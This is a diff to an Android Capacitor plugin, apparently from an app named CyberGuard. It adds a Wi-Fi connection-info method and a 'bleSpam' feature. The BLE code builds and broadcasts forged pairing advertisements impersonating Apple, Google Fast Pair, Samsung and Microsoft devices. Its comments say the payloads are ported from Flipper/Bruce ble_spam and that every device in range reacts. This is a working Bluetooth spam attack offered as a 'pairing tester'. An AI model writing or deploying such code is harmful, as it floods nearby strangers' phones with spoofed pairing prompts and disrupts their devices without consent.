@@ -1,10 +1,22 @@
 package com.cyberguard.app;
 
 import android.Manifest;
+import android.bluetooth.BluetoothAdapter;
+import android.bluetooth.BluetoothManager;
+import android.bluetooth.le.AdvertiseCallback;
+import android.bluetooth.le.AdvertiseData;
+import android.bluetooth.le.AdvertiseSettings;
+import android.bluetooth.le.BluetoothLeAdvertiser;
 import android.content.Context;
 import android.content.pm.PackageManager;
+import android.net.DhcpInfo;
 import android.net.wifi.ScanResult;
+import android.net.wifi.WifiInfo;
 import android.net.wifi.WifiManager;
+import android.os.Build;
+import android.os.Handler;
+import android.os.Looper;
+import android.os.ParcelUuid;
 
 import androidx.core.content.ContextCompat;
 
@@ -21,6 +33,7 @@ import com.getcapacitor.annotation.PermissionCallback;
 import java.net.InetSocketAddress;
 import java.net.Socket;
 import java.net.URL;
+import java.nio.charset.StandardCharsets;
 import java.security.PublicKey;
 import java.security.cert.Certificate;
 import java.security.cert.X509Certificate;
@@ -28,6 +41,7 @@ import java.util.ArrayList;
 import java.util.Collection;
 import java.util.List;
 import java.util.Map;
+import java.util.Random;
 import java.util.concurrent.ExecutorService;
 import java.util.concurrent.Executors;
 
@@ -52,6 +66,13 @@ import javax.net.ssl.SSLSocketFactory;
                 Manifest.permission.ACCESS_COARSE_LOCATION
             },
             alias = "location"
+        ),
+        @Permission(
+            strings = {
+                Manifest.permission.BLUETOOTH_ADVERTISE,
+                Manifest.permission.BLUETOOTH_CONNECT
+            },
+            alias = "bluetooth"
         )
     }
 )
@@ -129,9 +150,22 @@ public class BruceToolsPlugin extends Plugin {
     @PermissionCallback
     private void locationCallback(PluginCall call) {
         if (getPermissionState("location") == PermissionState.GRANTED) {
-            wifiScan(call);
+            if ("info".equals(call.getString("op"))) {
+                wifiInfo(call);
+            } else {
+                wifiScan(call);
+            }
         } else {
-            call.reject("Permission de localisation refusée : Android l'exige pour lister les réseaux Wi-Fi.");
+            call.reject("Permission de localisation refusée : Android l'exige pour les données Wi-Fi.");
+        }
+    }
+
+    @PermissionCallback
+    private void bluetoothCallback(PluginCall call) {
+        if (getPermissionState("bluetooth") == PermissionState.GRANTED) {
+            bleSpam(call);
+        } else {
+            call.reject("Permission Bluetooth refusée.");
         }
     }
 
@@ -367,5 +401,234 @@ public class BruceToolsPlugin extends Plugin {
             }
         }
         return null;
+    }
+
+    // ------------------------------------------------------- Infos connexion
+    @PluginMethod
+    public void wifiInfo(PluginCall call) {
+        if (getPermissionState("location") != PermissionState.GRANTED) {
+            requestPermissionForAlias("location", call, "locationCallback");
+            return;
+        }
+        executor.execute(() -> {
+            try {
+                WifiManager wm = (WifiManager) getContext()
+                        .getApplicationContext()
+                        .getSystemService(Context.WIFI_SERVICE);
+                WifiInfo wi = wm.getConnectionInfo();
+                DhcpInfo dhcp = wm.getDhcpInfo();
+
+                String ssid = wi.getSSID();
+                if (ssid != null) ssid = ssid.replace("\"", "");
+                boolean unknown = ssid == null || ssid.isEmpty() || ssid.equals("<unknown ssid>");
+
+                JSObject o = new JSObject();
+                o.put("ssid", unknown ? "" : ssid);
+                o.put("bssid", wi.getBSSID() == null ? "" : wi.getBSSID());
+                o.put("rssi", wi.getRssi());
+                o.put("linkSpeed", wi.getLinkSpeed());
+                o.put("frequency", wi.getFrequency());
+                o.put("channel", freqToChannel(wi.getFrequency()));
+                o.put("ip", intToIp(wi.getIpAddress()));
+                o.put("gateway", intToIp(dhcp.gateway));
+                o.put("netmask", intToIp(dhcp.netmask));
+                o.put("dns1", intToIp(dhcp.dns1));
+                o.put("dns2", intToIp(dhcp.dns2));
+                o.put("dhcp", intToIp(dhcp.serverAddress));
+                o.put("connected", !unknown && wi.getNetworkId() != -1);
+                call.resolve(o);
+            } catch (Exception e) {
+                call.reject("Connexion Wi-Fi illisible : " + e.getMessage());
+            }
+        });
+    }
+
+    private String intToIp(int ip) {
+        return String.format("%d.%d.%d.%d", ip & 0xff, (ip >> 8) & 0xff, (ip >> 16) & 0xff, (ip >>> 24) & 0xff);
+    }
+
+    // ------------------------------------------------- Testeur d'appairage BLE
+    // Publicités BLE réelles (payloads de recherche AppleJuice / Bruce / Flipper).
+    // Rafale bornée : 5 à 15 secondes. TOUT appareil dans la portée réagit.
+    @PluginMethod
+    public void bleSpam(PluginCall call) {
+        String type = call.getString("type", "apple");
+        int duration = call.getInt("durationMs", 8000);
+        if (duration < 5000) duration = 5000;
+        if (duration > 15000) duration = 15000;
+
+        if (Build.VERSION.SDK_INT >= 31
+                && getPermissionState("bluetooth") != PermissionState.GRANTED) {
+            requestPermissionForAlias("bluetooth", call, "bluetoothCallback");
+            return;
+        }
+
+        final int dur = duration;
+        final String ftype = type;
+        new Handler(Looper.getMainLooper()).post(() -> {
+            try {
+                BluetoothManager bm =
+                        (BluetoothManager) getContext().getSystemService(Context.BLUETOOTH_SERVICE);
+                BluetoothAdapter adapter = bm != null ? bm.getAdapter() : null;
+                if (adapter == null) {
+                    call.reject("Bluetooth non disponible sur cet appareil.");
+                    return;
+                }
+                if (!adapter.isEnabled()) {
+                    call.reject("Bluetooth désactivé — activez-le dans les réglages.");
+                    return;
+                }
+                BluetoothLeAdvertiser adv = adapter.getBluetoothLeAdvertiser();
+                if (adv == null) {
+                    call.reject("La publicité BLE n'est pas prise en charge ici.");
+                    return;
+                }
+
+                Random rnd = new Random();
+                AdvertiseData data = buildSpamData(ftype, rnd);
+                AdvertiseSettings settings = new AdvertiseSettings.Builder()
+                        .setAdvertiseMode(AdvertiseSettings.ADVERTISE_MODE_LOW_LATENCY)
+                        .setTxPowerLevel(AdvertiseSettings.ADVERTISE_TX_POWER_HIGH)
+                        .setConnectable(false)
+                        .setTimeout(0)
+                        .build();
+
+                final boolean[] settled = {false};
+                final AdvertiseCallback cb = new AdvertiseCallback() {
+                    @Override
+                    public void onAdvertisingStarted(AdvertiseSettings settingsIn) {
+                        // le timer ci-dessous conclut
+                    }
+
+                    @Override
+                    public void onAdvertisingFailed(int error) {
+                        if (settled[0]) return;
+                        settled[0] = true;
+                        call.reject("Échec de la publicité BLE (code " + error
+                                + " — vérifiez que Bluetooth n'est pas utilisé par un autre app).");
+                    }
+                };
+
+                adv.startAdvertising(settings, data, cb);
+
+                new Handler(Looper.getMainLooper()).postDelayed(() -> {
+                    try {
+                        adv.stopAdvertising(cb);
+                    } catch (Exception ignored) {
+                    }
+                    if (!settled[0]) {
+                        settled[0] = true;
+                        JSObject ret = new JSObject();
+                        ret.put("type", ftype);
+                        ret.put("durationMs", dur);
+                        ret.put("status", "done");
+                        call.resolve(ret);
+                    }
+                }, dur);
+
+            } catch (SecurityException se) {
+                call.reject("Permission Bluetooth manquante.");
+            } catch (Exception e) {
+                call.reject("Erreur BLE : " + e.getMessage());
+            }
+        });
+    }
+
+    private AdvertiseData buildSpamData(String type, Random rnd) {
+        AdvertiseData.Builder b = new AdvertiseData.Builder();
+        switch (type) {
+            case "apple":
+            case "apple_nd": {
+                // ProximityPair (Apple Continuity) — porté de Bruce / Flipper ble_spam
+                int[] ids = {
+                    0x0E20, 0x1420, 0x2420, 0x2820, 0x2920, 0x2B20, 0x2C20, 0x0620,
+                    0x0A20, 0x1020, 0x0055, 0x0030, 0x0220, 0x0F20, 0x1320, 0x0320,
+                    0x0B20, 0x0C20, 0x1120, 0x0520, 0x0920, 0x1720, 0x1220, 0x1620,
+                    0x2520, 0x2620, 0x2F20
+                };
+                int id = ids[rnd.nextInt(ids.length)];
+                byte[] p = new byte[27];
+                p[0] = 0x07;                       // type Continuity : ProximityPair
+                p[1] = 0x19;                       // taille 25
+                p[2] = (byte) ("apple_nd".equals(type) ? 0x01 : 0x07);
+                p[3] = (byte) (id >> 8);
+                p[4] = (byte) (id & 0xFF);
+                p[5] = 0x55;                       // status
+                p[6] = (byte) rnd.nextInt(256);    // batterie
+                p[7] = (byte) rnd.nextInt(256);
+                p[8] = (byte) rnd.nextInt(256);
+                p[9] = 0x00;                       // couleur
+                p[10] = 0x00;                      // réservé
+                for (int i = 11; i < 27; i++) p[i] = (byte) rnd.nextInt(256);
+                b.addManufacturerData(0x004C, p);
+                break;
+            }
+            case "google": {
+                // Google Fast Pair — service FE2C, modèle3 octets
+                int[] models = {
+                    0x0001F0, 0x000047, 0x470000, 0x00000A, 0x0A0000, 0x00000B,
+                    0x0B0000, 0x00000D, 0x000007, 0x070000, 0x000009, 0x090000,
+                    0x000048, 0x001000, 0x00B727, 0x01E5CE, 0x0200F0, 0x00F7D4,
+                    0x1E89A7, 0x0577B1, 0x05A9BC, 0xCD8256, 0x821F66, 0xF52494,
+                    0x718FA4, 0x92BBBD, 0x0000F0, 0x000006
+                };
+                int model = models[rnd.nextInt(models.length)];
+                ParcelUuid fe2c = new ParcelUuid(
+                        java.util.UUID.fromString("0000fe2c-0000-1000-8000-00805f9b34fb"));
+                b.addServiceUuid(fe2c);
+                b.addServiceData(fe2c, new byte[]{
+                        (byte) (model >> 16), (byte) (model >> 8), (byte) model});
+                b.addTxPowerLevel();
+                break;
+            }
+            case "samsung": {
+                // Samsung EasySetup — Galaxy Watch (manufacturer 0x0075)
+                int[] watch = {
+                    0x1A, 0x01, 0x02, 0x03, 0x04, 0x05, 0x06, 0x07, 0x08, 0x09,
+                    0x0A, 0x0B, 0x0C, 0x11, 0x12, 0x13, 0x14, 0x15, 0x16, 0x17,
+                    0x18, 0x1B, 0x1C, 0x1D, 0x1E, 0x20, 0x21, 0x22, 0x23, 0x24,
+                    0x25, 0x26, 0x27, 0x28, 0x29, 0x2A, 0x30, 0x31, 0x32, 0x33,
+                    0x40, 0x41, 0x42, 0x60, 0x61, 0x62
+                };
+                int model = watch[rnd.nextInt(watch.length)];
+                b.addManufacturerData(0x0075, new byte[]{
+                        0x01, 0x00, 0x02, 0x00, 0x01, 0x01, (byte) 0xFF,
+                        0x00, 0x00, 0x43, (byte) model});
+                b.addFlags(0x06);
+                break;
+            }
+            case "microsoft": {
+                // Microsoft Swift Pair (manufacturer 0x0006 + nom)
+                String[] names = {
+                    "Surface Keyboard", "Arc Mouse", "Sculpt Ergonomic",
+                    "Designer Keyboard", "Swift Pair Device", "Xbox Controller"
+                };
+                String name = names[rnd.nextInt(names.length)];
+                byte[] nb = name.getBytes(StandardCharsets.UTF_8);
+                byte[] p = new byte[3 + nb.length];
+                p[0] = 0x03;
+                p[1] = 0x00;
+                p[2] = (byte) 0x80;
+                System.arraycopy(nb, 0, p, 3, nb.length);
+                b.addManufacturerData(0x0006, p);
+                b.addFlags(0x06);
+                break;
+            }
+            default: {
+                int[] ids = {0x0220, 0x0E20, 0x0055};
+                int id = ids[rnd.nextInt(ids.length)];
+                byte[] p = new byte[27];
+                p[0] = 0x07;
+                p[1] = 0x19;
+                p[2] = 0x07;
+                p[3] = (byte) (id >> 8);
+                p[4] = (byte) (id & 0xFF);
+                p[5] = 0x55;
+                for (int i = 6; i < 27; i++) p[i] = (byte) rnd.nextInt(256);
+                b.addManufacturerData(0x004C, p);
+                break;
+            }
+        }
+        return b.build();
     }
 }
